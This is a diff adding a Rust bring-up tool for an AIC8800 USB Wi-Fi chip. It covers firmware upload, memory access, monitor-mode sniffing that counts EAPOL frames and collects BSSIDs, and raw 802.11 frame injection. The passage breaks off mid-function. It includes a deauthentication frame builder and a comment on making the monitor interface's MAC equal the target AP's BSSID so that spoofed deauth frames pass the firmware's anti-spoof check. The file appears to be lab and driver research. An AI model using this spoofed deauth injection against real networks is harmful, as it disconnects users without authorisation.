@@ -1,0 +1,2070 @@
+#![allow(dead_code, unused_variables)]
+// AIC8800 stack bring-up over WinUSB (rusb).
+// Replicates the aicwf_set_cmd_tx Linux driver format.
+// Lab-only: prints real chip responses via EP0x81.
+//
+// NOTE: Device firmware must be loaded first (vendor driver + power cycle + rebind).
+// Without firmware, EP0x02 writes succeed but no CFM responses arrive.
+//
+// Task ids (enum task_id from lmac_msg.h): TASK_MM=0, TASK_DBG=1, TASK_SCAN=2, TASK_SCANU=4, TASK_ME=5.
+// Message id = (task << 10) + index within the task enum.
+use rusb::{Context, DeviceHandle, UsbContext};
+use std::sync::atomic::{AtomicU16, AtomicU8, Ordering};
+use std::time::{Duration, Instant};
+
+const VID: u16 = 0xA69C;
+// 8D80 = ROM/bootloader (aqui SI acepta bulk: es el que descarga firmware)
+// 8D83 = firmware en RAM (IPC rwnx: MM/SCAN/ME, RX por EP0x81)
+const PID_ROM: u16 = 0x8D80;
+const PID_FW: u16 = 0x8D83;
+// Endpoints: el ROM (8D80) usa 0x01 OUT / 0x82 IN; el firmware (8D83) 0x02/0x81.
+// Se fijan al abrir el dispositivo (ver set_endpoints_from_descriptor).
+static EP_OUT: AtomicU8 = AtomicU8::new(0x02);
+static EP_IN: AtomicU8 = AtomicU8::new(0x81);
+static EP_OUT_MAX_PACKET: AtomicU16 = AtomicU16::new(0);
+static EP_DATA_OUT: AtomicU8 = AtomicU8::new(0x01);
+static EP_DATA_OUT_MAX_PACKET: AtomicU16 = AtomicU16::new(0);
+
+fn ep_out() -> u8 { EP_OUT.load(Ordering::Relaxed) }
+fn ep_in() -> u8 { EP_IN.load(Ordering::Relaxed) }
+fn ep_data_out() -> u8 { EP_DATA_OUT.load(Ordering::Relaxed) }
+
+fn preferred_bulk_out(
+    rom_ep: Option<(u8, u16)>,
+    runtime_msg_ep: Option<(u8, u16)>,
+    fallback_ep: Option<(u8, u16)>,
+) -> (u8, u16) {
+    // La carga/IPC del D80 medido usa EP0x02; EP0x01 pertenece a otro pipe
+    // y devuelve timeout aunque el descriptor lo anuncie.
+    runtime_msg_ep.or(fallback_ep).or(rom_ep).unwrap_or((0x02, 0))
+}
+
+fn needs_zero_packet(len: usize, max_packet: u16) -> bool {
+    max_packet != 0 && len != 0 && len % max_packet as usize == 0
+}
+
+/// Toma los endpoints bulk reales del descriptor de la configuracion activa.
+fn set_endpoints_from_descriptor(h: &DeviceHandle<Context>) {
+    // OJO: rusb::config_descriptor(i) usa el INDICE (0-based), no el bConfigurationValue.
+    let Ok(cd) = h.device().config_descriptor(0) else { return };
+    let mut out_rom: Option<(u8, u16)> = None;
+    let mut out_runtime_msg: Option<(u8, u16)> = None;
+    let mut out_fallback: Option<(u8, u16)> = None;
+    let mut in_fallback: Option<u8> = None;
+    for itf in cd.interfaces() {
+        for de in itf.descriptors() {
+            for ep in de.endpoint_descriptors() {
+                if ep.transfer_type() == rusb::TransferType::Bulk {
+                    match ep.direction() {
+                        rusb::Direction::Out => {
+                            let endpoint = (ep.address(), ep.max_packet_size());
+                            out_fallback.get_or_insert(endpoint);
+                            if ep.address() == 0x01 { out_rom = Some(endpoint); }
+                            if ep.address() == 0x02 { out_runtime_msg = Some(endpoint); }
+                        }
+                        rusb::Direction::In => { in_fallback.get_or_insert(ep.address()); }
+                    }
+                }
+            }
+        }
+    }
+    // Captura vendor: 8D80 ROM usa EP1/82; 8D83 tiene EP1 data y EP2 IPC/81.
+    // El loader ROM necesita EP1; el firmware activo usa su message pipe EP2.
+    let (out_ep, out_max_packet) =
+        preferred_bulk_out(out_rom, out_runtime_msg, out_fallback);
+    EP_OUT.store(out_ep, Ordering::Relaxed);
+    EP_OUT_MAX_PACKET.store(out_max_packet, Ordering::Relaxed);
+    if let Some(in_ep) = in_fallback {
+        EP_IN.store(in_ep, Ordering::Relaxed);
+    }
+    // AIC fullmac separa data TX (EP1) de IPC/cmd (EP2). No mezclar.
+    let (data_ep, data_mps) = out_rom.or(out_fallback).unwrap_or((0x01, 0));
+    EP_DATA_OUT.store(data_ep, Ordering::Relaxed);
+    EP_DATA_OUT_MAX_PACKET.store(data_mps, Ordering::Relaxed);
+}
+
+const DRV_TASK_ID: u16 = 100;
+
+const fn first_msg(task: u16) -> u16 { task << 10 }
+const TASK_MM: u16 = 0;
+const TASK_DBG: u16 = 1;
+const TASK_SCANU: u16 = 4;
+const TASK_ME: u16 = 5;
+
+const MM_RESET_REQ: u16 = first_msg(TASK_MM) + 0;
+const MM_START_REQ: u16 = first_msg(TASK_MM) + 2;
+const MM_VERSION_REQ: u16 = first_msg(TASK_MM) + 4;
+const MM_ADD_IF_REQ: u16 = first_msg(TASK_MM) + 6;
+const MM_SET_FILTER_REQ: u16 = first_msg(TASK_MM) + 14;
+const MM_SET_CHANNEL_REQ: u16 = first_msg(TASK_MM) + 16;
+const MM_SET_PS_MODE_REQ: u16 = first_msg(TASK_MM) + 49;
+const MM_SET_STACK_START_REQ: u16 = first_msg(TASK_MM) + 123;
+const MM_GET_FW_VERSION_REQ: u16 = first_msg(TASK_MM) + 128;
+const MM_GET_WIFI_DISABLE_REQ: u16 = first_msg(TASK_MM) + 132;
+const MM_BCN_CHANGE_REQ: u16 = first_msg(TASK_MM) + 63;
+const MM_BCN_CHANGE_CFM: u16 = first_msg(TASK_MM) + 64;
+
+// DBG message ids (LMAC_FIRST_MSG(TASK_DBG) = TASK_DBG << 10)
+const DBG_MEM_BLOCK_WRITE_REQ: u16 = first_msg(TASK_DBG) + 11;
+const DBG_MEM_BLOCK_WRITE_CFM: u16 = first_msg(TASK_DBG) + 12;
+const DBG_START_APP_REQ: u16 = first_msg(TASK_DBG) + 13;
+const DBG_START_APP_CFM: u16 = first_msg(TASK_DBG) + 14;
+const DBG_MEM_READ_REQ: u16 = first_msg(TASK_DBG) + 0;
+const DBG_MEM_READ_CFM: u16 = first_msg(TASK_DBG) + 1;
+const DBG_MEM_WRITE_REQ: u16 = first_msg(TASK_DBG) + 2;
+const DBG_MEM_WRITE_CFM: u16 = first_msg(TASK_DBG) + 3;
+const DBG_MEM_MASK_WRITE_REQ: u16 = first_msg(TASK_DBG) + 17;
+const DBG_MEM_MASK_WRITE_CFM: u16 = first_msg(TASK_DBG) + 18;
+
+// Firmware LMAC del D80 U02/U03 (lo que sube aicfw_download_fw_8800d80) y
+// registro del chip id que el bootloader expone para confirmar que habla bulk.
+const FW_FMAC_BASE: u32 = 0x0012_0000;
+const REG_CHIP_ID: u32 = 0x4050_0000;
+const REG_WDG_STOP: u32 = 0x7000_1408;
+
+const ME_CONFIG_MONITOR_REQ: u16 = first_msg(TASK_ME) + 17;
+const SCANU_START_REQ: u16 = first_msg(TASK_SCANU);
+
+const VIF_STA: u8 = 0;
+const VIF_MON: u8 = 4;
+const RX_HRL: usize = 60;
+
+const STA_M: [u8; 6] = [0x00, 0x1D, 0x43, 0x10, 0x0E, 0x69];
+const MON_M: [u8; 6] = [0x00, 0x1D, 0x43, 0x10, 0x0E, 0x6A];
+
+// AIC fullmac data TX (NO es mensaje LMAC `build_msg`):
+//   u16 pkt_len | u16 flags=0x0011 | u32 0 | u16 id | u16 dest | u16 src | u16 param_len
+// para IPC; los datos 802.11 usan USB data + `struct txdesc_api`.
+// Medido en Linux `aicwf_usb_bus_txdata`:
+//   usb_header[4] + sizeof(txdesc_api) + raw 802.11 + pad4,
+//   usb_header[2]=0x01 (data), `URB_ZERO_PACKET`.
+const AIC_TXDESC_LEN: usize = 28;
+const AIC_USB_TYPE_DATA: u8 = 0x01;
+const AIC_USB_TYPE_DATA_CFM: u8 = 0x12;
+const AIC_TX_ALIGNMENT: usize = 4;
+const TXU_CNTRL_MGMT: u16 = 1 << 3;
+const TXU_CNTRL_MGMT_ROBUST: u16 = 1 << 7;
+// Linux `rwnx_txq_unk_vif_init`: los mgmt van por RWNX_HWQ_VO (3).
+const AIC_HWQ_VO: u8 = 3;
+// `status_desc_addr` en frames raw: bit30 = fixed_rate, bits[10:0] = rate_config.
+// rate_config = format(11) | bw(7) | mcs(0). NON_HT + BW20 + idx4 = 6 Mbps OFDM
+// (idx0 es 1 Mbps CCK y NO es valido en 5 GHz).
+const AIC_TXSTATUS_FIXED_RATE: u32 = 1 << 30;
+const AIC_TXSTATUS_NEED_CFM: u32 = 1 << 31;
+const AIC_RATE_6M_20MHZ: u32 = 4;
+
+fn build_msg(id: u16, dest: u16, src: u16, params: &[u8]) -> Vec<u8> {
+    // Formato MEDIDO contra el driver del vendor (USBPcap):
+    //   u16 len (= total-4) | u16 flags=0x0011 | u32 0 |
+    //   u16 id | u16 dest | u16 src | u16 param_len | params
+    // Antes se escribia param_len en 4 bytes -> paquetes 2 B mas largos que su
+    // propio campo len y el ROM los rechazaba (write Timeout).
+    let plen = params.len() as u16;
+    let m_len = 16u32 + plen as u32;
+    let mut b = Vec::with_capacity(m_len as usize);
+    b.extend_from_slice(&((m_len - 4) as u16).to_le_bytes());
+    b.extend_from_slice(&[0x11, 0x00]);
+    b.extend_from_slice(&[0u8; 4]);
+    b.extend_from_slice(&id.to_le_bytes());
+    b.extend_from_slice(&dest.to_le_bytes());
+    b.extend_from_slice(&src.to_le_bytes());
+    b.extend_from_slice(&plen.to_le_bytes());
+    b.extend_from_slice(params);
+    b
+}
+
+fn build_aic_txdesc(packet_len: u16, vif_idx: u8, staid: u8, status_desc_addr: u32,
+                    flags: u16) -> Vec<u8> {
+    // `struct txdesc_api { struct hostdesc host; }`, FULLMAC hostdesc, sin
+    // CONFIG_RWNX_MUMIMO_TX/AGG_TX: 28 bytes. `eth_*` queda a cero para raw 802.11 mgmt.
+    let mut d = Vec::with_capacity(AIC_TXDESC_LEN);
+    d.extend_from_slice(&packet_len.to_le_bytes()); // u16 packet_len
+    d.extend_from_slice(&0u16.to_le_bytes());      // u16 flags_ext
+    d.extend_from_slice(&status_desc_addr.to_le_bytes()); // u32 status_desc_addr
+    d.extend_from_slice(&[0u8; 6]);                // eth_dest_addr
+    d.extend_from_slice(&[0u8; 6]);                // eth_src_addr
+    d.extend_from_slice(&0u16.to_le_bytes());      // ethertype
+    d.push(AIC_HWQ_VO);                            // ac = hw_queue (VO para mgmt)
+    d.push(0xFF);                                  // tid = no QoS
+    d.push(vif_idx);                               // vif_idx
+    d.push(staid);                                 // staid
+    d.extend_from_slice(&flags.to_le_bytes());     // u16 flags
+    d
+}
+
+fn build_aic_data_packet(frame: &[u8], vif_idx: u8, staid: u8, status_desc_addr: u32,
+                         flags: u16) -> Vec<u8> {
+    let mut body = build_aic_txdesc(frame.len() as u16, vif_idx, staid, status_desc_addr, flags);
+    body.extend_from_slice(frame);
+    let pad = (AIC_TX_ALIGNMENT - (body.len() % AIC_TX_ALIGNMENT)) % AIC_TX_ALIGNMENT;
+    body.extend(std::iter::repeat(0u8).take(pad));
+    let buf_len = 4 + body.len();
+    let mut out = Vec::with_capacity(buf_len);
+    out.push((buf_len & 0xff) as u8);
+    out.push(((buf_len >> 8) & 0x0f) as u8);
+    out.push(AIC_USB_TYPE_DATA);
+    out.push(0);
+    out.extend_from_slice(&body);
+    out
+}
+
+fn build_aic_mgmt_frame(fc: u16, da: [u8; 6], sa: [u8; 6], bssid: [u8; 6],
+                        body: &[u8]) -> Vec<u8> {
+    let mut f = Vec::with_capacity(24 + body.len());
+    f.extend_from_slice(&fc.to_le_bytes());
+    f.extend_from_slice(&0u16.to_le_bytes()); // duration
+    f.extend_from_slice(&da);
+    f.extend_from_slice(&sa);
+    f.extend_from_slice(&bssid);
+    f.extend_from_slice(&0u16.to_le_bytes()); // seq ctl
+    f.extend_from_slice(body);
+    f
+}
+
+fn build_aic_deauth_frame(bssid: [u8; 6], da: [u8; 6], reason: u16) -> Vec<u8> {
+    build_aic_mgmt_frame(0x00C0, da, bssid, bssid, &reason.to_le_bytes())
+}
+
+fn build_aic_probe_req(bssid: [u8; 6], sa: [u8; 6], ssid: &[u8]) -> Vec<u8> {
+    let mut body = Vec::with_capacity(2 + ssid.len() + 6);
+    body.push(0); // SSID IE
+    body.push(ssid.len().min(32) as u8);
+    body.extend_from_slice(&ssid[..ssid.len().min(32)]);
+    body.extend_from_slice(&[1, 4, 0x82, 0x84, 0x8b, 0x96]); // rates basic 1/2/5.5/11
+    build_aic_mgmt_frame(0x0040, bssid, sa, bssid, &body)
+}
+
+fn build_aic_action_frame(bssid: [u8; 6], sa: [u8; 6]) -> Vec<u8> {
+    // Spectrum Management / Measurement Request (categoria 0, accion 0).
+    // Cualquier mgmt unicast valida recibe ACK de MAC; este subtipo (0xd0)
+    // ademas dispara `need_cfm` en el firmware (igual que Linux).
+    build_aic_mgmt_frame(0x00D0, bssid, sa, bssid, &[0, 0, 0, 0, 0])
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+struct AicTxCfm {
+    status: u32,
+    used_idx: u32,
+}
+
+impl AicTxCfm {
+    fn tx_done(self) -> bool {
+        // Linux `union rwnx_hw_txstatus`: bit0 tx_done; status==0 -> tx_done=1.
+        self.status == 0 || (self.status & 0x1) != 0
+    }
+    fn retry_required(self) -> bool { (self.status & 0x2) != 0 }
+    fn sw_retry_required(self) -> bool { (self.status & 0x4) != 0 }
+    fn acknowledged(self) -> bool { (self.status & 0x8) != 0 }
+}
+
+fn parse_aic_tx_cfm(buf: &[u8]) -> Option<AicTxCfm> {
+    if buf.len() < 12 || buf[2] & 0x7f != AIC_USB_TYPE_DATA_CFM { return None; }
+    let pkt_len = u16::from_le_bytes([buf[0], buf[1]]) as usize;
+    if pkt_len < 8 || 4usize.checked_add(pkt_len)? > buf.len() { return None; }
+    Some(AicTxCfm {
+        status: u32::from_le_bytes([buf[4], buf[5], buf[6], buf[7]]),
+        used_idx: u32::from_le_bytes([buf[8], buf[9], buf[10], buf[11]]),
+    })
+}
+
+fn send_aic_data(h: &DeviceHandle<Context>, packet: &[u8], wait_cfm: bool)
+    -> Result<Option<AicTxCfm>, String> {
+    let ep = ep_data_out();
+    match h.write_bulk(ep, packet, Duration::from_millis(1500)) {
+        Ok(n) if n == packet.len() => {}
+        Ok(n) => return Err(format!("AIC TX short write: {n}/{}", packet.len())),
+        Err(e) => return Err(format!("AIC TX write ERR EP{ep:#04x}: {e:?}")),
+    }
+    let mps = EP_DATA_OUT_MAX_PACKET.load(Ordering::Relaxed);
+    if needs_zero_packet(packet.len(), mps) {
+        match h.write_bulk(ep, &[], Duration::from_millis(500)) {
+            Ok(0) => {}
+            Ok(n) => return Err(format!("AIC TX unexpected ZLP write length: {n}")),
+            Err(e) => return Err(format!("AIC TX ZLP ERR EP{ep:#04x}: {e:?}")),
+        }
+    }
+    // Linux `aicwf_process_rxframes`: `USB_TYPE_CFG_DATA_CFM=0x12`, params en `msg+4`.
+    // No confundir con IPC `USB_TYPE_CFG_CMD_RSP=0x11` ni con USB completion.
+    // Solo se espera CFM si el frame lo pidio (`status_desc_addr` bit31).
+    if !wait_cfm {
+        return Ok(None);
+    }
+    let dl = Instant::now() + Duration::from_millis(500);
+    let mut cfm_buf = [0u8; 512];
+    while Instant::now() < dl {
+        match h.read_bulk(ep_in(), &mut cfm_buf, Duration::from_millis(100)) {
+            Ok(n) => {
+                if std::env::var("AIC_DEBUG_EP81").is_ok() {
+                    println!("AIC_TX_EP81 raw n={n} {}", hex_str(&cfm_buf[..n.min(32)]));
+                }
+                if let Some(cfm) = parse_aic_tx_cfm(&cfm_buf[..n]) { return Ok(Some(cfm)); }
+            }
+            Err(_) => {}
+        }
+    }
+    Ok(None)
+}
+
+fn hex_str(b: &[u8]) -> String {
+    b.iter().map(|x| format!("{x:02x}")).collect::<Vec<_>>().join("")
+}
+
+fn parse_cfg_cfm(buf: &[u8]) -> Option<(u16, Vec<u8>)> {
+    if buf.len() < 16 || buf[2] & 0x7f != 0x11 {
+        return None;
+    }
+    let id = u16::from_le_bytes([buf[4], buf[5]]);
+    let param_len = u16::from_le_bytes([buf[10], buf[11]]) as usize;
+    let end = 16usize.checked_add(param_len)?;
+    if end > buf.len() {
+        return None;
+    }
+    Some((id, buf[16..end].to_vec()))
+}
+
+fn read_m(h: &DeviceHandle<Context>, buf: &mut [u8], timeout: Duration) -> Option<(u16, Vec<u8>)> {
+    let n = h.read_bulk(ep_in(), buf, timeout).ok()?;
+    parse_cfg_cfm(&buf[..n])
+}
+
+fn send_c(h: &DeviceHandle<Context>, buf: &mut [u8], name: &str, id: u16, dest: u16,
+       params: &[u8], want: u16, ms: u64) -> Option<Vec<u8>> {
+    let msg = build_msg(id, dest, DRV_TASK_ID, params);
+    match h.write_bulk(ep_out(), &msg, Duration::from_millis(1500)) {
+        Ok(n) if n == msg.len() => {},
+        Ok(n) => {
+            println!("{name}: short write: {n}/{} bytes", msg.len());
+            return None;
+        }
+        Err(e) => { println!("{name}: write ERR: {:?}", e); return None; }
+    }
+    if needs_zero_packet(msg.len(), EP_OUT_MAX_PACKET.load(Ordering::Relaxed)) {
+        match h.write_bulk(ep_out(), &[], Duration::from_millis(500)) {
+            Ok(0) => {}
+            Ok(n) => {
+                println!("{name}: unexpected ZLP write length: {n}");
+                return None;
+            }
+            Err(e) => {
+                println!("{name}: ZLP write ERR: {:?}", e);
+                return None;
+            }
+        }
+    }
+    let dl = Instant::now() + Duration::from_millis(ms);
+    while Instant::now() < dl {
+        match read_m(h, buf, Duration::from_millis(250)) {
+            Some((rid, p)) => {
+                let t = if rid == want { "OK" } else { "--" };
+                println!("{name}: [{t}] id={rid} len={} {}", p.len(), hex_str(&p[..p.len().min(32)]));
+                if rid == want { return Some(p); }
+            }
+            None => continue,
+        }
+    }
+    println!("{name}: CFM not gotten (expected id={want})");
+    None
+}
+
+fn build_bcn_req(bcn_ptr: u32, bcn_len: u16, tim_oft: u16, tim_len: u8, inst_nbr: u8, csa_oft: [u8; 2]) -> Vec<u8> {
+    let mut sp = Vec::new();
+    sp.extend_from_slice(&bcn_ptr.to_le_bytes());
+    sp.extend_from_slice(&bcn_len.to_le_bytes());
+    sp.extend_from_slice(&tim_oft.to_le_bytes());
+    sp.push(tim_len);
+    sp.push(inst_nbr);
+    sp.extend_from_slice(&csa_oft);
+    sp
+}
+
+fn bring_up_k(h: &DeviceHandle<Context>, buf: &mut [u8], vif_type: u8,
+       mac: [u8; 6], label: &str) -> Option<u8> {
+    send_c(h, buf, "MM_RESET", MM_RESET_REQ, TASK_MM, &[], MM_RESET_REQ + 1, 800);
+    send_c(h, buf, "MM_SET_STACK_START", MM_SET_STACK_START_REQ, TASK_MM, &[1, 0, 0x20, 0],
+       MM_SET_STACK_START_REQ + 1, 1200);
+    let sp = vec![0u8; 64 + 4 + 2];
+    send_c(h, buf, "MM_START", MM_START_REQ, TASK_MM, &sp, MM_START_REQ + 1, 1500);
+    send_c(h, buf, "MM_SET_PS_MODE", MM_SET_PS_MODE_REQ, TASK_MM, &[0], MM_SET_PS_MODE_REQ + 1, 600);
+
+    let mut ifp = vec![vif_type];
+    ifp.extend_from_slice(&mac);
+    ifp.push(0);
+    let p = send_c(h, buf, label, MM_ADD_IF_REQ, TASK_MM, &ifp, MM_ADD_IF_REQ + 1, 1000)?;
+    let status = *p.first().unwrap_or(&0xff);
+    let vif = *p.get(1).unwrap_or(&0xff);
+    println!("  ADD_IF({vif_type}) status={status} inst_nbr={vif}");
+    Some(vif)
+}
+
+fn bring_up(h: &DeviceHandle<Context>, buf: &mut [u8]) -> Option<u8> {
+    bring_up_k(h, buf, VIF_STA, STA_M, "MM_ADD_IF")
+}
+
+fn build_monitor_params(freq: u16) -> Vec<u8> {
+    let band: u8 = if freq > 3000 { 1 } else { 0 };
+    let mut mp = Vec::with_capacity(13);
+    mp.push(band);
+    mp.push(0);
+    mp.extend_from_slice(&freq.to_le_bytes());
+    mp.extend_from_slice(&freq.to_le_bytes());
+    mp.extend_from_slice(&0u16.to_le_bytes());
+    mp.push(20);
+    mp.push(0);
+    mp.push(1);
+    mp.push(0);
+    mp.push(0);
+    mp
+}
+
+fn start_monitor_vif(h: &DeviceHandle<Context>, buf: &mut [u8]) -> Option<u8> {
+    start_monitor_vif_mac(h, buf, MON_M)
+}
+
+/// Crea el vif monitor con una MAC concreta. Si la MAC del vif coincide con la
+/// SA del frame, el firmware lo acepta (el anti-spoof compara SA con la MAC del
+/// vif). Para deauth de-AP: vif MAC = BSSID del AP.
+fn start_monitor_vif_mac(h: &DeviceHandle<Context>, buf: &mut [u8], mac: [u8; 6]) -> Option<u8> {
+    let Some(v) = bring_up_k(h, buf, VIF_MON, mac, "MM_ADD_IF(monitor)") else {
+        println!("cannot create monitor vif");
+        return None;
+    };
+    Some(v)
+}
+
+fn set_monitor_channel(h: &DeviceHandle<Context>, buf: &mut [u8], freq: u16) -> bool {
+    if let Some(p) = send_c(
+        h,
+        buf,
+        "ME_MONITOR",
+        ME_CONFIG_MONITOR_REQ,
+        TASK_ME,
+        &build_monitor_params(freq),
+        ME_CONFIG_MONITOR_REQ + 1,
+        1500,
+    ) {
+        println!("  idx={} chan={}", p.first().copied().unwrap_or(0xff),
+             hex_str(&p[1.min(p.len())..p.len().min(11)]));
+        true
+    } else {
+        false
+    }
+}
+
+fn monitor_listen(h: &DeviceHandle<Context>, v: u8, freq: u16, secs: u64) -> usize {
+    let band: u8 = if freq > 3000 { 1 } else { 0 };
+    println!("monitor vif={v} freq={freq} band={band}: listening {secs}s...");
+    let mut db = vec![0u8; 16384];
+    let dl = Instant::now() + Duration::from_secs(secs);
+    let (mut t, mut mg, mut da, mut ct, mut ep) = (0usize, 0usize, 0usize, 0usize, 0usize);
+    let mut bss: Vec<[u8; 6]> = Vec::new();
+    let mut sh = 0usize;
+    while Instant::now() < dl {
+        let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+            Ok(n) => n,
+            Err(_) => continue,
+        };
+        if n < 4 || (db[2] & 0x10) == 0x10 { continue; }
+        let pl = u16::from_le_bytes([db[0], db[1]]) as usize;
+        if n < RX_HRL || pl < 24 { continue; }
+        let en = (RX_HRL + pl).min(n);
+        let f = &db[RX_HRL..en];
+        if f.len() < 24 { continue; }
+        let fc = u16::from_le_bytes([f[0], f[1]]);
+        let ft = (fc >> 2) & 3;
+        let st = (fc >> 4) & 0xf;
+        let ri = { let r = db[14] as i8; if r != -128 && r != 0 { r } else { db[18] as i8 } };
+        t += 1;
+        match ft { 0 => mg += 1, 1 => ct += 1, 2 => da += 1, _ => {} }
+        if ft == 2 && f.windows(2).take(44).any(|w| w == [0x88, 0x8e]) { ep += 1; }
+        let bssid: [u8; 6] = f[16..22].try_into().unwrap_or([0; 6]);
+        if ft == 0 && (st == 8 || st == 5) && !bss.contains(&bssid) {
+            bss.push(bssid);
+        }
+        if sh < 12 {
+            sh += 1;
+            let ssid = if ft == 0 && (st == 8 || st == 5) { parse_beac(f).0 } else { String::new() };
+            println!("  #{t}: fc=0x{fc:04x} t={ft}/{st} len={pl} rssi={ri} a1={} a2={} a3={} ssid={:?}",
+                mac_str(&f[4..10]), mac_str(&f[10..16]), mac_str(&f[16..22]), ssid);
+        }
+    }
+    println!("\nmonitor: total={t} mgmt={mg} data={da} ctrl={ct} eapol={ep}");
+    println!("BSSIDs seen ({}):", bss.len());
+    for b in &bss { println!("  {}", mac_str(b)); }
+    println!("monitor: channel {freq} MHz frames={t}");
+    t
+}
+
+struct RxFrame {
+    fc: u16,
+    a1: [u8; 6],
+    a2: [u8; 6],
+    a3: [u8; 6],
+    len: usize,
+}
+
+fn rx_frame(db: &[u8], n: usize) -> Option<(RxFrame, &[u8])> {
+    if n < 4 || (db[2] & 0x10) == 0x10 {
+        return None;
+    }
+    let pl = u16::from_le_bytes([db[0], db[1]]) as usize;
+    if n < RX_HRL || pl < 24 {
+        return None;
+    }
+    let en = (RX_HRL + pl).min(n);
+    if en < RX_HRL + 24 {
+        return None;
+    }
+    let f = &db[RX_HRL..en];
+    Some((
+        RxFrame {
+            fc: u16::from_le_bytes([f[0], f[1]]),
+            a1: f[4..10].try_into().ok()?,
+            a2: f[10..16].try_into().ok()?,
+            a3: f[16..22].try_into().ok()?,
+            len: pl,
+        },
+        f,
+    ))
+}
+
+fn is_group(addr: [u8; 6]) -> bool {
+    addr[0] & 0x01 != 0
+}
+
+fn monitor_p(h: &DeviceHandle<Context>, buf: &mut [u8], freq: u16, secs: u64) -> usize {
+    let Some(v) = start_monitor_vif(h, buf) else { return 0 };
+    if !set_monitor_channel(h, buf, freq) {
+        println!("monitor channel {freq} MHz: configuration failed");
+        return 0;
+    }
+    monitor_listen(h, v, freq, secs)
+}
+
+fn monitor_multi_p(h: &DeviceHandle<Context>, buf: &mut [u8], freqs: &[u16], secs: u64) -> usize {
+    let Some(v) = start_monitor_vif(h, buf) else { return 0 };
+    let mut total = 0;
+    for &freq in freqs {
+        if !set_monitor_channel(h, buf, freq) {
+            println!("monitor channel {freq} MHz: configuration failed; stopping");
+            break;
+        }
+        total += monitor_listen(h, v, freq, secs);
+    }
+    println!("monitor multi: total frames={total}");
+    total
+}
+
+fn parse_beac(payload: &[u8]) -> (String, Option<u8>) {
+    let mut ssid = String::new();
+    let mut chan = None;
+    if payload.len() < 36 { return (ssid, chan); }
+    let mut i = 36usize;
+    while i + 2 <= payload.len() {
+        let eid = payload[i];
+        let elen = payload[i + 1] as usize;
+        if i + 2 + elen > payload.len() { break; }
+        let body = &payload[i + 2..i + 2 + elen];
+        match eid {
+            0 => ssid = String::from_utf8_lossy(body).to_string(),
+            3 if !body.is_empty() => chan = Some(body[0]),
+            _ => {}
+        }
+        i += 2 + elen;
+    }
+    (ssid, chan)
+}
+
+fn mac_str(b: &[u8]) -> String {
+    b.iter().map(|x| format!("{x:02x}")).collect::<Vec<_>>().join(":")
+}
+
+fn parse_mac(s: &str) -> Option<[u8; 6]> {
+    let parts: Vec<u8> = s.split([':', '-']).filter_map(|p| u8::from_str_radix(p, 16).ok()).collect();
+    if parts.len() != 6 { None } else { Some(parts.try_into().ok()?) }
+}
+
+fn upload_fw(h: &DeviceHandle<Context>, buf: &mut [u8], data: &[u8], base_addr: u32) -> bool {
+    let mut off = 0usize;
+    let total = data.len();
+    while off < total {
+        let chunk = (total - off).min(1024);
+        let mut params = Vec::with_capacity(8 + chunk);
+        params.extend_from_slice(&(base_addr + off as u32).to_le_bytes());
+        params.extend_from_slice(&(chunk as u32).to_le_bytes());
+        params.extend_from_slice(&data[off..off + chunk]);
+        let r = send_c(h, buf, "DBG_MEM_BLOCK_WRITE", DBG_MEM_BLOCK_WRITE_REQ, TASK_DBG,
+            &params, DBG_MEM_BLOCK_WRITE_CFM, 2000);
+        if r.is_none() {
+            println!("  firmware upload FAIL at offset {off}");
+            return false;
+        }
+        off += chunk;
+        if off % (1024 * 64) == 0 || off >= total {
+            println!("  uploaded {off}/{total} bytes");
+        }
+    }
+    println!("  firmware upload OK: {total} bytes at 0x{base_addr:08x}");
+    true
+}
+
+fn mem_write(h: &DeviceHandle<Context>, buf: &mut [u8], addr: u32, val: u32) -> bool {
+    let mut params = Vec::with_capacity(8);
+    params.extend_from_slice(&addr.to_le_bytes());
+    params.extend_from_slice(&val.to_le_bytes());
+    send_c(h, buf, "DBG_MEM_WRITE", DBG_MEM_WRITE_REQ, TASK_DBG, &params, DBG_MEM_WRITE_CFM, 2000).is_some()
+}
+
+/// DBG_MEM_MASK_WRITE: addr + mask + val (lo usa el vendor para 0x40506024).
+fn mem_mask_write(h: &DeviceHandle<Context>, buf: &mut [u8], addr: u32, mask: u32, val: u32) -> bool {
+    let mut params = Vec::with_capacity(12);
+    params.extend_from_slice(&addr.to_le_bytes());
+    params.extend_from_slice(&mask.to_le_bytes());
+    params.extend_from_slice(&val.to_le_bytes());
+    send_c(h, buf, "DBG_MEM_MASK_WRITE", DBG_MEM_MASK_WRITE_REQ, TASK_DBG, &params,
+        DBG_MEM_MASK_WRITE_CFM, 2000).is_some()
+}
+
+/// DBG_MEM_READ: el CFM trae memaddr(4) + memdata(4) en los params.
+fn mem_read(h: &DeviceHandle<Context>, buf: &mut [u8], addr: u32) -> Option<u32> {
+    let p = send_c(h, buf, "DBG_MEM_READ", DBG_MEM_READ_REQ, TASK_DBG, &addr.to_le_bytes(),
+        DBG_MEM_READ_CFM, 2000)?;
+    if p.len() >= 8 {
+        Some(u32::from_le_bytes([p[4], p[5], p[6], p[7]]))
+    } else { None }
+}
+
+/// Abre el AIC8800 en cualquiera de sus dos modos (ROM 8D80 o firmware 8D83).
+/// Se usa tras un reset para detectar en que PID ha re-enumerado.
+fn open_any() -> Option<(DeviceHandle<Context>, u16)> {
+    let ctx = Context::new().ok()?;
+    for dev in ctx.devices().ok()?.iter() {
+        if let Ok(d) = dev.device_descriptor() {
+            if d.vendor_id() == VID && (d.product_id() == PID_ROM || d.product_id() == PID_FW) {
+                let pid = d.product_id();
+                let h = dev.open().ok()?;
+                h.set_auto_detach_kernel_driver(true).ok();
+                // No tocar la configuracion activa: hacerlo resetea el chip y
+                // invalida el handle bajo WinUSB.
+                let _ = h.claim_interface(0);
+                set_endpoints_from_descriptor(&h);
+                let _ = h.clear_halt(ep_out());
+                let _ = h.clear_halt(ep_in());
+                return Some((h, pid));
+            }
+        }
+    }
+    None
+}
+
+/// Secuencia de arranque del bootloader, IDENTICA a la del driver del vendor
+/// (medida con USBPcap sobre el ROM 8D80, 326 mensajes):
+///   READ 0x40500000 / 0x00000004 / 0x40100020
+///   WRITE 0x40100020=3, 0x40500010=2
+///   MASK_WRITE 0x40506024 (mask 0xff) = 0xdf
+///   BLOCK WRITE 1024 B desde 0x00120000 (fmacfw_8800d80_u02.bin, 324720 B)
+///   READ 0x00120000 (verificacion)  ->  START_APP 0x00120000 arg=1
+fn rom_boot(h: &DeviceHandle<Context>, path: &str, base_addr: u32) -> bool {
